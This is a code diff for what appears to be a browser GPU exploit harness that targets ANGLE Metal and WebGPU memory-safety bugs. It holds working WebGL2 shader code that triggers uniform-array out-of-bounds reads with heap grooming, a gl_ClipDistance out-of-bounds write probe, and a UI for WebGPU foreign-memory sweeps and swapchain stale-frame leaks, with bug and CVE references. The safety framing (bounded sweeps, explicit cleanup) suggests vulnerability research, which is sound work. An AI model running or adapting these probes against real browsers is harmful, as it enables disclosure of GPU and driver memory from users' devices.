+    gl.bindBuffer(gl.UNIFORM_BUFFER, ubo);
+    gl.bufferData(gl.UNIFORM_BUFFER, uboArr, gl.STATIC_DRAW);
+    gl.bindBufferBase(gl.UNIFORM_BUFFER, 0, ubo);
+    var clampScratches = [];
+    if (doGroom) {
+      for (var sn = 0; sn < 4; sn++) {
+        var sArr = new Uint32Array(20);
+        for (var sj = 0; sj < 20; sj++) sArr[sj] = (0xB00B0000 | (sn << 8) | sj) >>> 0;
+        var sb = gl.createBuffer();
+        gl.bindBuffer(gl.UNIFORM_BUFFER, sb);
+        gl.bufferData(gl.UNIFORM_BUFFER, sArr, gl.STATIC_DRAW);
+        clampScratches.push(sb);
+      }
+      gl.bindBufferBase(gl.UNIFORM_BUFFER, 0, ubo);
+    }
+    gl.uniform4ui(gl.getUniformLocation(p, "u_params"), 5, start, 0, 0);
+
+    var errSetup = gl.getError();
+    gl.clear(gl.COLOR_BUFFER_BIT);
+    var errClear = gl.getError();
+    gl.drawArrays(gl.TRIANGLES, 0, 3);
+    var errDraw = gl.getError();
+    if (lost > 0 || gl.isContextLost()) {
+      rec.lost = lost;
+      rec.verdict = "CONTEXT LOST";
+      gpuClampSet("gpuClampVerdict", rec.verdict);
+      gpuClampSet("gpuClampErr", "draw=" + errDraw + " read=skipped clear=" + errClear);
+      gpuClampSet("gpuClampLost", String(lost));
+      gpuClampLog("stop: WebGL2 context lost after draw (lost=" + lost + ")");
+      return;
+    }
+    var px = new Uint32Array(W * 4);
+    gl.readPixels(0, 0, W, 1, gl.RGBA_INTEGER, gl.UNSIGNED_INT, px);
+    var errRead = gl.getError();
+    if (lost > 0 || gl.isContextLost()) {
+      rec.lost = lost;
+      rec.verdict = "CONTEXT LOST";
+      gpuClampSet("gpuClampVerdict", rec.verdict);
+      gpuClampSet("gpuClampErr", "draw=" + errDraw + " read=" + errRead + " clear=" + errClear);
+      gpuClampSet("gpuClampLost", String(lost));
+      gpuClampLog("stop: WebGL2 context lost after readPixels (lost=" + lost + ")");
+      return;
+    }
+
+    var lines = [], nonzeroWords = 0, nonzeroIndices = 0, neighborWords = 0;
+    var firstIdx = -1, firstHex = "", lastIdx = -1, lastHex = "";
+    var clampIndices = 0, canaryIndices = 0, nonClampIndices = 0;
+    var hex32 = gpuClampHex32;
+    for (var x = 0; x < W; x++) {
+      var w = [px[x * 4] >>> 0, px[x * 4 + 1] >>> 0, px[x * 4 + 2] >>> 0, px[x * 4 + 3] >>> 0];
+      var idx = start + x;
+      var off = (idx - 4) * 16;
+      var nz = 0;
+      for (var k = 0; k < 4; k++) {
+        if (w[k] !== 0) nz++;
+        if ((w[k] >>> 16) === 0xB00B) neighborWords++;
+      }
+      if (nz > 0) {
+        nonzeroWords += nz;
+        nonzeroIndices++;
+        if (firstIdx < 0) {
+          firstIdx = idx;
+          firstHex = hex32(w[0]) + " " + hex32(w[1]) + " " + hex32(w[2]) + " " + hex32(w[3]);
+        }
+        lastIdx = idx;
+        lastHex = hex32(w[0]) + " " + hex32(w[1]) + " " + hex32(w[2]) + " " + hex32(w[3]);
+      }
+      var cls = gpuClampClassify(w);
+      if (cls === "tag3/CLAMP") clampIndices++;
+      if (cls === "CANARY") canaryIndices++;
+      if (cls !== "tag3/CLAMP") nonClampIndices++;
+      var offHex = Math.abs(off).toString(16).toUpperCase();
+      while (offHex.length < 4) offHex = "0" + offHex;
+      var clsShort = cls === "tag3/CLAMP" ? "CL" : (cls === "CANARY" ? "KY" : (cls === "NEIGHBOR" ? "NB" : ".."));
+      lines.push(String(idx).padStart(3, " ") +
+        " " + (off >= 0 ? "+" : "-") + offHex +
+        " " + hex32(w[0]) + " " + hex32(w[1]) + " " + hex32(w[2]) + " " + hex32(w[3]) +
+        " " + clsShort);
+    }
+    var verdict;
+    if (errDraw !== 0 || errRead !== 0) verdict = "GL ERROR · draw=" + errDraw + " read=" + errRead;
+    else if (nonClampIndices > 0) verdict = "POSITIVE · clamp eliminated";
+    else verdict = "NEGATIVE · clamped to idx 3";
+
+    rec.verdict = verdict;
+    rec.errSetup = errSetup;
+    rec.errClear = errClear;
+    rec.errDraw = errDraw;
+    rec.errRead = errRead;
+    rec.nonzeroWords = nonzeroWords;
+    rec.nonzeroIndices = nonzeroIndices;
+    rec.firstNonzero = firstIdx;
+    rec.lastNonzero = lastIdx;
+    rec.clampIndices = clampIndices;
+    rec.canaryIndices = canaryIndices;
+    rec.nonClampIndices = nonClampIndices;
+    rec.neighborWords = neighborWords;
+    rec.lost = lost;
+    rec.lines = lines;
+    gpuClampState.last = rec;
+    try { window.__gpuClampLast = rec; } catch (eL) {}
+
+    gpuClampSet("gpuClampVerdict", verdict);
+    gpuClampSet("gpuClampRange", start + ".." + end + " · " + W + "w · " + (W * 16) + "B");
+    gpuClampSet("gpuClampNonzero", nonzeroWords + "/" + (W * 4) + "w · " + nonzeroIndices + "/" + W + "idx");
+    gpuClampSet("gpuClampFirst", firstIdx >= 0 ? ("idx " + firstIdx + " · " + firstHex) : "—");
+    gpuClampSet("gpuClampLast", lastIdx >= 0 ? ("idx " + lastIdx + " · " + lastHex) : "—");
+    gpuClampSet("gpuClampErr", "draw=" + errDraw + " read=" + errRead + " clear=" + errClear + (errSetup ? " setup=" + errSetup : ""));
+    gpuClampSet("gpuClampNeighbor", neighborWords ? (neighborWords + " words @ +256B") : "0");
+    gpuClampSet("gpuClampLost", String(lost));
+    if (wordsEl) wordsEl.textContent = lines.join("\n");
+    gpuClampRenderHist(px, W);
+    gpuClampLog("done: " + verdict + " · nonzero " + nonzeroWords + "/" + (W * 4) + " words (" +
+      nonzeroIndices + "/" + W + " indices) · first=" + (firstIdx < 0 ? "—" : firstIdx) +
+      " last=" + (lastIdx < 0 ? "—" : lastIdx) + " · clampHits=" + clampIndices +
+      " · canaryHits=" + canaryIndices + " · neighborHits=" + neighborWords);
+    gpuClampLog("gl: setup=" + errSetup + " clear=" + errClear + " (1282 expected on integer FBO) draw=" +
+      errDraw + " read=" + errRead + " · contextLost=" + lost);
+  } catch (e) {
+    var msg = (e && e.message) ? e.message : String(e);
+    rec.errors.push(msg);
+    rec.lost = lost;
+    rec.verdict = lost > 0 ? "CONTEXT LOST" : "ERROR";
+    gpuClampState.last = rec;
+    try { window.__gpuClampLast = rec; } catch (eL2) {}
+    gpuClampSet("gpuClampVerdict", rec.verdict);
+    gpuClampSet("gpuClampErr", msg);
+    gpuClampSet("gpuClampLost", String(lost));
+    if (wordsEl) wordsEl.textContent = "error: " + msg;
+    gpuClampLog("error: " + msg);
+  } finally {
+    gpuClampCleanup();
+    gpuClampLog("cleanup: probe context released (WEBGL_lose_context), canvas removed");
+    gpuState.running = false;
+    gpuClampSet("gpuClampElapsed", Math.round(gpuNow() - t0) + " ms");
+  }
+}
+function gpuClampWriteRun() {
+  if (gpuState.running) return;
+  var idxEl = $("gpuClampWIndex");
+  var index = gpuParseU32(idxEl ? idxEl.value : "4", 4);
+  if (index < 4) index = 4;
+  if (index > 32) index = 32;
+  if (idxEl) idxEl.value = String(index);
+  gpuState.running = true;
+  ++gpuState.seq;
+  var logEl = $("gpuClampWLog"), logs = [];
+  function L(s) { logs.push("[" + nowStr() + "] " + s); if (logs.length > 80) logs.shift(); if (logEl) { logEl.textContent = logs.join("\n"); try { logEl.scrollTop = logEl.scrollHeight; } catch (e) {} } }
+  function S(id, v) { var e = $(id); if (e) e.textContent = String(v == null ? "—" : v); }
+  S("gpuClampWVerdict", "running…"); S("gpuClampWIdx", index); S("gpuClampWSlot3", "—");
+  S("gpuClampWRead", "—"); S("gpuClampWcd02", "—"); S("gpuClampWErr", "—");
+  L("start: ClipDistance OOB write index=" + index + " (gl_ClipDistance[" + index + "]=10.0)");
+  var canvas = null, gl = null, lost = 0;
+  try {
+    canvas = document.createElement("canvas");
+    canvas.width = 1; canvas.height = 1;
+    canvas.style.cssText = "position:absolute;left:-9999px;top:0;width:1px;height:1px;opacity:0;pointer-events:none";
+    canvas.setAttribute("aria-hidden", "true");
+    document.body.appendChild(canvas);
+    gl = canvas.getContext("webgl2", { antialias: false, depth: false, stencil: false, powerPreference: "low-power" });
+    if (!gl) throw new Error("no WebGL2 context");
+    canvas.addEventListener("webglcontextlost", function (e) { lost++; try { e.preventDefault(); } catch (e2) {} }, false);
+    if (gl.isContextLost()) { lost++; throw new Error("context lost before setup"); }
+    if (!gl.getExtension("WEBGL_clip_cull_distance")) throw new Error("WEBGL_clip_cull_distance unavailable");
+    var tex = gl.createTexture();
+    gl.bindTexture(gl.TEXTURE_2D, tex);
+    gl.texStorage2D(gl.TEXTURE_2D, 1, gl.RGBA32UI, 1, 1);
+    var fb = gl.createFramebuffer();
+    gl.bindFramebuffer(gl.FRAMEBUFFER, fb);
+    gl.framebufferTexture2D(gl.FRAMEBUFFER, gl.COLOR_ATTACHMENT0, gl.TEXTURE_2D, tex, 0);
+    if (gl.checkFramebufferStatus(gl.FRAMEBUFFER) !== gl.FRAMEBUFFER_COMPLETE) throw new Error("FBO incomplete");
+    gl.viewport(0, 0, 1, 1);
+    var st = gl.createTexture();
+    gl.activeTexture(gl.TEXTURE0);
+    gl.bindTexture(gl.TEXTURE_2D, st);
+    gl.texStorage2D(gl.TEXTURE_2D, 1, gl.RGBA8, 4, 4);
+    gl.texParameteri(gl.TEXTURE_2D, gl.TEXTURE_MIN_FILTER, gl.NEAREST);
+    gl.texParameteri(gl.TEXTURE_2D, gl.TEXTURE_MAG_FILTER, gl.NEAREST);
+    var VS = '#version 300 es\n' +
+      '#extension GL_ANGLE_clip_cull_distance : require\n' +
+      'precision highp float;\nprecision highp int;\n' +
+      'uniform sampler2D u_tex;\nuniform uvec4 u_params;\n' +
+      'out float gl_ClipDistance[4];\nflat out uvec4 v_result;\n' +
+      'void main(){\n' +
+      '  gl_Position = vec4(float((gl_VertexID & 1) << 2) - 1.0, float((gl_VertexID & 2) << 1) - 1.0, 0.0, 1.0);\n' +
+      '  uint scratch[8];\n  for (int k = 0; k < 8; k++) { scratch[k] = u_params.z; }\n' +
+      '  uint index = u_params.y;\n  if (index > 3u) {\n    ivec2 sz = textureSize(u_tex, 32);\n    scratch[(sz.x > 0) ? 7u : 0u] = 0u;\n  }\n' +
+      '  gl_ClipDistance[0] = 1.0;\n  gl_ClipDistance[1] = 2.0;\n  gl_ClipDistance[2] = 3.0;\n  gl_ClipDistance[3] = 4.0;\n' +
+      '  gl_ClipDistance[index] = 10.0;\n  float readVal = gl_ClipDistance[index];\n' +
+      '  uint s = scratch[u_params.z & 7u] & u_params.z;\n' +
+      '  v_result = uvec4(uint(gl_ClipDistance[3]) + s, uint(readVal), uint(gl_ClipDistance[0]), uint(gl_ClipDistance[2]));\n' +
+      '}';
+    var FS = '#version 300 es\nprecision highp float;\nprecision highp int;\nflat in uvec4 v_result;\nout uvec4 outColor;\nvoid main(){ outColor = v_result; }';
+    function sh(type, src) {
+      var s = gl.createShader(type);
+      gl.shaderSource(s, src); gl.compileShader(s);
+      if (!gl.getShaderParameter(s, gl.COMPILE_STATUS)) throw new Error("compile: " + gl.getShaderInfoLog(s));
+      return s;
+    }
+    var p = gl.createProgram();
+    gl.attachShader(p, sh(gl.VERTEX_SHADER, VS));
+    gl.attachShader(p, sh(gl.FRAGMENT_SHADER, FS));
+    gl.linkProgram(p);
+    if (!gl.getProgramParameter(p, gl.LINK_STATUS)) throw new Error("link: " + gl.getProgramInfoLog(p));
+    gl.useProgram(p);
+    gl.uniform1i(gl.getUniformLocation(p, "u_tex"), 0);
+    gl.uniform4ui(gl.getUniformLocation(p, "u_params"), 5, index, 0, 0);
+    gl.drawArrays(gl.TRIANGLES, 0, 3);
+    var errDraw = gl.getError();
+    var px = new Uint32Array(4);
+    gl.readPixels(0, 0, 1, 1, gl.RGBA_INTEGER, gl.UNSIGNED_INT, px);
+    var errRead = gl.getError();
+    var cd3 = px[0] >>> 0, readN = px[1] >>> 0, cd0 = px[2] >>> 0, cd2 = px[3] >>> 0;
+    var verdict;
+    if (errDraw !== 0 || errRead !== 0) verdict = "GL ERROR";
+    else if (cd3 === 4 && readN === 10 && cd0 === 1 && cd2 === 3) verdict = "UNCLAMPED WRITE CONFIRMED";
+    else if (cd3 === 10 && readN === 10) verdict = "CLAMPED (fixed behavior)";
+    else verdict = "UNEXPECTED";
+    S("gpuClampWVerdict", verdict);
+    S("gpuClampWIdx", String(index));
+    S("gpuClampWSlot3", String(cd3));
+    S("gpuClampWRead", String(readN));
+    S("gpuClampWcd02", cd0 + " / " + cd2);
+    S("gpuClampWErr", "draw=" + errDraw + " read=" + errRead + " lost=" + lost);
+    L("done: " + verdict + " index=" + index + " cd3=" + cd3 + " readSlot=" + readN + " cd0=" + cd0 + " cd2=" + cd2 + " errDraw=" + errDraw + " errRead=" + errRead + " lost=" + lost);
+  } catch (e) {
+    var msg = (e && e.message) ? e.message : String(e);
+    S("gpuClampWVerdict", "ERROR");
+    S("gpuClampWErr", msg);
+    L("error: " + msg);
+  } finally {
+    try { if (gl) { var le = gl.getExtension("WEBGL_lose_context"); if (le) le.loseContext(); } } catch (eL) {}
+    try { if (canvas && canvas.parentNode) canvas.parentNode.removeChild(canvas); } catch (eC) {}
+    gpuState.running = false;
+    L("cleanup: probe context released (WEBGL_lose_context), canvas removed");
+  }
+}
+function renderGpu() {
+  var hosted = isHosted();
+  var info = gpuNavigatorInfo();
+  var badgeCls = info ? (hosted ? "live" : "demo") : "off";
+  var badgeTxt = info ? (hosted ? "LIVE" : "LOCAL") : "NO GPU";
+  $("appContent").innerHTML =
+    '<div class="card">' +
+      '<div class="row between"><h2 style="margin:0">GPU · ANGLE clamp-elimination OOB read</h2></div>' +
+      '<div class="tiny" style="margin-top:3px"><b>ANGLE Metal fast-math/LOD clamp elimination</b> · main-only fixes <code>cc266b6f0998</code> / <code>caa138cd3f31</code> / <code>7c075bfe677e</code> · pre-fix 24B156</div>' +
+      '<div class="gpu-clamp-controls">' +
+        '<div class="gpu-clamp-range">' +
+          '<label for="gpuClampStart">Start <input id="gpuClampStart" type="text" inputmode="numeric" value="4" autocapitalize="off" autocomplete="off" spellcheck="false"></label>' +
+          '<label for="gpuClampEnd">End <input id="gpuClampEnd" type="text" inputmode="numeric" value="131" autocapitalize="off" autocomplete="off" spellcheck="false"></label>' +
+        '</div>' +
+        '<button class="btn green" id="gpuClampRun" type="button">Run clamp OOB read</button>' +
+      '</div>' +
+      '<div class="kb-stats gpu-clamp-stats" id="gpuClampStats" style="margin-top:8px">' +
+        '<div class="kb-stat wide"><div class="k">Verdict</div><div class="v mono" id="gpuClampVerdict">—</div></div>' +
+        '<div class="kb-stat"><div class="k">Indices</div><div class="v mono" id="gpuClampRange">—</div></div>' +
+        '<div class="kb-stat"><div class="k">Nonzero</div><div class="v mono" id="gpuClampNonzero">—</div></div>' +
+        '<div class="kb-stat"><div class="k">Neighbor</div><div class="v mono" id="gpuClampNeighbor">—</div></div>' +
+        '<div class="kb-stat"><div class="k">First</div><div class="v mono" id="gpuClampFirst">—</div></div>' +
+        '<div class="kb-stat"><div class="k">Last</div><div class="v mono" id="gpuClampLast">—</div></div>' +
+        '<div class="kb-stat"><div class="k">GL error</div><div class="v mono" id="gpuClampErr">—</div></div>' +
+      '</div>' +
+      '<div class="tiny" style="margin-top:6px">Full OOB words · all indices (vertical scroll; idx +offset hex×4 CL/KY/NB/..)</div>' +
+      '<pre class="out gpu-clamp-words" id="gpuClampWords">—</pre>' +
+      '<hr class="gpu-sep">' +
+      '<div class="tiny"><b>Byte histogram</b> · 16 bins (0x00–0xFF) + Shannon entropy</div>' +
+      '<pre class="out" id="gpuClampHist" style="max-height:none">—</pre>' +
+      '<div class="gpu-hist-graph" id="gpuClampHistGraph"></div>' +
+      '<hr class="gpu-sep">' +
+      '<div class="tiny"><b>Groom</b></div>' +
+      '<label class="switch-row" for="gpuClampGroom" style="margin-top:6px"><span>+256 B same-bucket neighbor (4 × 80 B UBO scratches, tags 0xB00B…)</span><input id="gpuClampGroom" type="checkbox" checked><span class="switch"></span></label>' +
+      '<div class="tiny" style="margin-top:4px">Groom allocates four 80 B UBO scratches after the victim; they appear at +256 B (idx 16..20, tags 0xB00B…). Default sweep 4..131 (128 indices = 512 words = 2048 B); bounded to ≤512 indices. Index 4 is the first slot past <code>uvec4 u_array[4]</code>.</div>' +
+      '<hr class="gpu-sep">' +
+      '<div class="tiny"><b>Bug</b></div>' +
+      '<div class="tiny" style="margin-top:4px"><b>ANGLE Metal fast-math/LOD clamp elimination</b> · main-only fixes <code>cc266b6f0998</code> / <code>caa138cd3f31</code> / <code>7c075bfe677e</code> · pre-fix on 24B156 (not 27.3-fixed; no CVE assigned in our notes)</div>' +
+      '<div class="tiny" style="margin-top:4px">Dynamic uniform-array indices emit <code>ANGLE_int_clamp</code> in MSL, which Metal LLVM deletes under fast-math/LOD-UB. Fragment-stage UBO OOB read sweeps indices 4..131 into ANGLE\'s internal dynamic staging buffer, disclosing structured per-draw driver words + a ~1.3 KB high-entropy blob identical across contexts. Read-only: no gl_ClipDistance OOB write, one fresh WebGL2 context per Run, bounded sweep, explicit cleanup.</div>' +
+      '<hr class="gpu-sep">' +
+      '<div class="tiny"><b>Log</b></div>' +
+      '<pre class="out gpu-log" id="gpuClampLog" style="max-height:180px">ready · press Run clamp OOB read.</pre>' +
+      '<hr class="gpu-sep">' +
+      '<div class="tiny"><b>ClipDistance OOB write probe</b></div>' +
+      '<div class="tiny" style="margin-top:4px">Same clamp elimination, write side: <code>gl_ClipDistance[index] = 10.0</code> via <code>WEBGL_clip_cull_distance</code> (main-only fix <code>7c075bfe677e</code>). Verifies by reading back the written slot (should be 10.0 while slot 3 stays 4.0). Target is shader-visible emulated ClipDistance varying/thread-output memory, not ANGLE/driver heap; bounded single draw, index 4..32.</div>' +
+      '<div class="gpu-clamp-range" style="margin-top:6px">' +
+        '<label for="gpuClampWIndex">Index <input id="gpuClampWIndex" type="text" inputmode="numeric" value="4" autocapitalize="off" autocomplete="off" spellcheck="false"></label>' +
+      '</div>' +
+      '<button class="btn green" id="gpuClampWRun" type="button" style="width:100%;margin-top:6px">Run ClipDistance OOB write</button>' +
+      '<div class="kb-stats gpu-clamp-stats" id="gpuClampWStats" style="margin-top:8px">' +
+        '<div class="kb-stat wide"><div class="k">Verdict</div><div class="v mono" id="gpuClampWVerdict">—</div></div>' +
+        '<div class="kb-stat"><div class="k">Index</div><div class="v mono" id="gpuClampWIdx">—</div></div>' +
+        '<div class="kb-stat"><div class="k">Slot 3</div><div class="v mono" id="gpuClampWSlot3">—</div></div>' +
+        '<div class="kb-stat"><div class="k">Read slot</div><div class="v mono" id="gpuClampWRead">—</div></div>' +
+        '<div class="kb-stat"><div class="k">cd0 / cd2</div><div class="v mono" id="gpuClampWcd02">—</div></div>' +
+        '<div class="kb-stat"><div class="k">GL error</div><div class="v mono" id="gpuClampWErr">—</div></div>' +
+      '</div>' +
+      '<pre class="out gpu-log" id="gpuClampWLog" style="max-height:140px">ready · press Run ClipDistance OOB write.</pre>' +
+    '</div>' +
+    '<div class="card">' +
+      '<div class="row between"><h2 style="margin:0">GPU · WebGPU OOB read · foreign GPU words</h2><span class="pill ' + badgeCls + '" id="gpu266fBadge">' + badgeTxt + '</span></div>' +
+      '<div class="tiny" style="margin-top:6px"><b>WebGPU bug 327266</b> · CVE-2026-145407 / CVE-2026-145405 · fixed in 27.3 · pre-fix on 24B156</div>' +
+      '<div class="tiny" style="margin-top:4px">327266 OOB sweep with <b>no canary writes</b>: fresh device, reads unknown GPU-process/allocator structures (U1/U2/U6 family). Excludes zero, black pixel, sentinels, and known canaries; small ints / float-like words are shown as unknown structured words.</div>' +
+      '<div class="kb-stats" id="gpu266fStats" style="margin-top:8px">' +
+        '<div class="kb-stat"><div class="k">Verdict</div><div class="v mono" id="gpu266fVerdict">—</div></div>' +
+        '<div class="kb-stat"><div class="k">Offset</div><div class="v mono" id="gpu266fOffset">—</div></div>' +
+        '<div class="kb-stat"><div class="k">Read bytes</div><div class="v mono" id="gpu266fRead">—</div></div>' +
+        '<div class="kb-stat"><div class="k">Unknown words</div><div class="v mono" id="gpu266fCount">—</div></div>' +
+        '<div class="kb-stat"><div class="k">Val error</div><div class="v mono" id="gpu266fVal">—</div></div>' +
+      '</div>' +
+      '<div class="gpu-266-grid" style="margin-top:8px">' +
+        '<div><label for="gpu266fOffset">OOB offset (bytes, or auto)</label><input id="gpu266fOffset" type="text" inputmode="numeric" value="auto" autocapitalize="off" autocomplete="off" spellcheck="false"></div>' +
+        '<div><label for="gpu266fRead">Read size</label><select id="gpu266fRead">' +
+          '<option value="512">512 B (32 windows)</option>' +
+          '<option value="1024" selected>1 KiB (64 windows)</option>' +
+          '<option value="2048">2 KiB (128 windows)</option>' +
+          '<option value="4096">4 KiB (256 windows)</option>' +
+        '</select></div>' +
+      '</div>' +
+      '<div class="btnrow">' +
+        '<button class="btn green" id="gpu266fRun" type="button">Run foreign word sweep</button>' +
+        '<button class="btn gray" id="gpu266fStop" type="button" disabled>Stop</button>' +
+      '</div>' +
+      '<div class="tiny" style="margin-top:8px">Unknown foreign words (offset: word)</div>' +
+      '<pre class="out gpu-preview" id="gpu266fWords" style="max-height:none">—</pre>' +
+      '<div class="tiny" style="margin-top:6px">OOB words (all)</div>' +
+      '<pre class="out gpu-preview" id="gpu266fAll" style="max-height:260px">—</pre>' +
+      '<pre class="out gpu-log" id="gpu266fLog" style="max-height:180px">ready · press Run foreign word sweep.</pre>' +
+    '</div>' +
+    '<hr class="gpu-sep">' +
+    '<div class="card">' +
+      '<div class="row between"><h2 style="margin:0">Swapchain stale-frame leak · bugs 327290 / 334235</h2><span class="pill ' + badgeCls + '" id="gpuBadge">' + badgeTxt + '</span></div>' +
+      '<div class="tiny" id="gpuStatus" style="margin-top:6px">Same-process attacker-seeded readback: seeds a WebGPU canvas with our own pattern/colors, then clear+discard readback returns that previous frame (not foreign/cross-process memory). Fixed in 27.3; no CVE assigned.</div>' +
+      '<div class="kb-stats" id="gpuStats">' +
+        '<div class="kb-stat"><div class="k">Nonzero words</div><div class="v mono" id="gpuStatNonzero">—</div></div>' +
+        '<div class="kb-stat"><div class="k">Nonzero bytes</div><div class="v mono" id="gpuStatBytes">—</div></div>' +
+        '<div class="kb-stat"><div class="k">First word</div><div class="v mono" id="gpuStatFirst">—</div></div>' +
+        '<div class="kb-stat"><div class="k">Read bytes</div><div class="v mono" id="gpuStatRead">—</div></div>' +
+        '<div class="kb-stat"><div class="k">Seed match</div><div class="v mono" id="gpuStatMatch">—</div></div>' +
+        '<div class="kb-stat"><div class="k">Leaks / iters</div><div class="v mono" id="gpuStatLeaks">—</div></div>' +
+        '<div class="kb-stat"><div class="k">Entropy</div><div class="v mono" id="gpuStatEntropy">—</div></div>' +
+        '<div class="kb-stat"><div class="k">Val errors</div><div class="v mono" id="gpuStatValErr">—</div></div>' +
+        '<div class="kb-stat"><div class="k">Elapsed</div><div class="v mono" id="gpuStatElapsed">—</div></div>' +
+        '<div class="kb-stat"><div class="k">Device</div><div class="v mono" id="gpuStatDevice">—</div></div>' +
+      '</div>' +
+      '<div class="btnrow">' +
+        '<button class="btn green" id="gpuRun" type="button">Run leak test</button>' +
+        '<button class="btn gray" id="gpuStop" type="button" disabled>Stop</button>' +
+      '</div>' +
+      '<div class="tiny" style="margin-top:10px">Byte histogram · 16 bins (0x00–0xFF) + Shannon entropy</div>' +
+      '<pre class="out" id="gpuHist" style="max-height:none">—</pre>' +
+      '<div class="gpu-hist-graph" id="gpuHistGraph"></div>' +
+      '<div class="tiny" style="margin-top:10px">Leaked GPU data · rendered as image</div>' +
+      '<div class="gpu-img-wrap"><canvas id="gpuImage" width="1" height="1"></canvas></div>' +
+      '<div class="tiny" id="gpuImageNote" style="margin-top:4px">—</div>' +
+      '<div class="tiny" style="margin-top:10px">Leak preview · hex prefix (first 256 bytes, 8 bytes/line, scrollable)</div>' +
+      '<pre class="out gpu-preview" id="gpuHex">—</pre>' +
+    '</div>' +
+    '<div class="card"><h2>Controls</h2>' +
+      '<div class="gpu-grid">' +
+        '<div><label for="gpuSize">Texture size</label><select id="gpuSize">' +
+          '<option value="32">32 × 32</option>' +
+          '<option value="64">64 × 64</option>' +
+          '<option value="128">128 × 128</option>' +
+          '<option value="256" selected>256 × 256</option>' +
+          '<option value="512">512 × 512</option>' +
+          '<option value="1024">1024 × 1024</option>' +
+        '</select></div>' +
+        '<div><label for="gpuFormat">Format</label><select id="gpuFormat">' +
+          '<option value="preferred" selected>preferred (canvas)</option>' +
+          '<option value="rgba8unorm">rgba8unorm</option>' +
+          '<option value="bgra8unorm">bgra8unorm</option>' +
+        '</select></div>' +
+        '<div class="full"><label for="gpuStoreMode">Pass load/store (discard trigger)</label><select id="gpuStoreMode">' +
+          '<option value="clear-discard" selected>clear + discard (327290 trigger)</option>' +
+          '<option value="clear-store">clear + store (control)</option>' +
+          '<option value="load-discard">load + discard (sibling)</option>' +
+          '<option value="load-store">load + store (334235 unsubmitted clear)</option>' +
+        '</select></div>' +
+        '<div><label for="gpuSeedPattern">Canvas seed</label><select id="gpuSeedPattern">' +
+          '<option value="pattern" selected>shader pattern (exact)</option>' +
+          '<option value="rgb">RGB clear cycle</option>' +
+        '</select></div>' +
+        '<div><label for="gpuSeedFrames">Seed frames</label><select id="gpuSeedFrames">' +
+          '<option value="0">0</option>' +
+          '<option value="1">1</option>' +
+          '<option value="2">2</option>' +
+          '<option value="3" selected>3</option>' +
+          '<option value="4">4</option>' +
+          '<option value="6">6</option>' +
+        '</select></div>' +
+        '<div><label for="gpuReadFrames">Read frames</label><select id="gpuReadFrames">' +
+          '<option value="1">1</option>' +
+          '<option value="2">2</option>' +
+          '<option value="3">3</option>' +
+          '<option value="4" selected>4</option>' +
+          '<option value="6">6</option>' +
+          '<option value="8">8</option>' +
+        '</select></div>' +
+      '</div>' +
+      '<div class="tiny gpu-hint">Canvas swapchain leak: seed frames, then discard + read back the full texture (max 1024×1024 = 4 MiB). Safe by design: no OOB draws, one device per Run, validation error scopes, device.lost handling, device.destroy() at the end. Closing the app stops/destroys an active run.</div>' +
+    '</div>' +
+    '<div class="card"><h2>Log</h2>' +
+      '<pre class="out gpu-log" id="gpuLog">ready · nothing run yet — press Run leak test.</pre>' +
+    '</div>';
+  var runBtn = $("gpuRun"), stopBtn = $("gpuStop");
+  if (runBtn) runBtn.addEventListener("click", function () { gpuRun(); });
+  if (stopBtn) stopBtn.addEventListener("click", function () { gpuStopRun(); });
+  var runF = $("gpu266fRun"), stopF = $("gpu266fStop");
+  if (runF) runF.addEventListener("click", function () { gpuRun327266Foreign(); });
+  if (stopF) stopF.addEventListener("click", function () { gpuStopRun(); });
+  var runC = $("gpuClampRun");
+  if (runC) runC.addEventListener("click", function () { gpuClampRun(); });
+  var cs = $("gpuClampStart"), ce = $("gpuClampEnd");
+  if (cs) cs.addEventListener("keydown", function (e) { if (e.key === "Enter") { e.preventDefault(); gpuClampRun(); } });
+  if (ce) ce.addEventListener("keydown", function (e) { if (e.key === "Enter") { e.preventDefault(); gpuClampRun(); } });
+  var runCW = $("gpuClampWRun");
+  if (runCW) runCW.addEventListener("click", function () { gpuClampWriteRun(); });
+  var cwIdx = $("gpuClampWIndex");
+  if (cwIdx) cwIdx.addEventListener("keydown", function (e) { if (e.key === "Enter") { e.preventDefault(); gpuClampWriteRun(); } });
+  gpuRenderPreview(gpuState.leakPreview || gpuState.lastPreview);
+}
+function afterGpu() {
+  var info = gpuNavigatorInfo();
+  var hosted = isHosted();
+  var badge = $("gpuBadge");
+  if (badge) {
+    badge.textContent = info ? (hosted ? "LIVE" : "LOCAL") : "NO GPU";
+    badge.className = "pill " + (info ? (hosted ? "live" : "demo") : "off");
+  }
+  var badge266f = $("gpu266fBadge");
+  if (badge266f) {
+    badge266f.textContent = info ? (hosted ? "LIVE" : "LOCAL") : "NO GPU";
+    badge266f.className = "pill " + (info ? (hosted ? "live" : "demo") : "off");
+  }
+  var st = $("gpuStatus");
+  if (st && !gpuState.running) {
+    st.textContent = info
+      ? ("WebGPU via " + info.where + " · bug 327290 (27.3-fixed; no CVE assigned) · explicit Run only · no OOB draws")
+      : "navigator.gpu unavailable — bug 327290 (27.3-fixed; no CVE assigned) · open on held HTTPS page";
+  }
+}
+function gpuParseU32(s, dflt) {
+  s = String(s == null ? "" : s).trim();
+  if (!s) return dflt;
+  var v = /^0x/i.test(s) ? parseInt(s, 16) : parseInt(s, 10);
+  if (!isFinite(v) || v < 0) return dflt;
+  return (v >>> 0);
+}
+async function gpu327266ProbeCore(device, POISON, L) {
+  var queue = device.queue;
+  var INDEX_COUNT = 32, VERTEX_COUNT = 4, VERTEX_STRIDE = 16;
+  var CLEAR_VALUE = { r: 1, g: 0, b: 0, a: 1 };
+  var CLEARED = "255,0,0,255", DREW_BLACK = "0,0,0,255", WARM_EXPECTED = "0,0,0,255";
+  var SENTINEL = [0xdeadbeef, 0xcafebabe, 0x41414141, 0x42424242];
+  var hex32 = function (w) { return "0x" + (w >>> 0).toString(16).padStart(8, "0"); };
+  var hexBytes = function (u8) { return Array.from ? Array.from(u8).map(function (x) { return x.toString(16).padStart(2, "0"); }).join("") : ""; };
+  var format = "rgba8unorm";
+  device.pushErrorScope("validation");
+  var module = device.createShaderModule({ label: "327266-xproc", code: [
+    "struct VSOut { @builtin(position) pos: vec4f, @location(0) @interpolate(flat) raw: vec4<u32>, }",
+    "@group(0) @binding(0) var<storage, read_write> outb : array<u32, 4>;",
+    "@vertex fn vs(@location(0) v: vec4f) -> VSOut { var o: VSOut; o.pos = vec4f(0, 0, 0, 1); o.raw = bitcast<vec4<u32>>(v); return o; }",
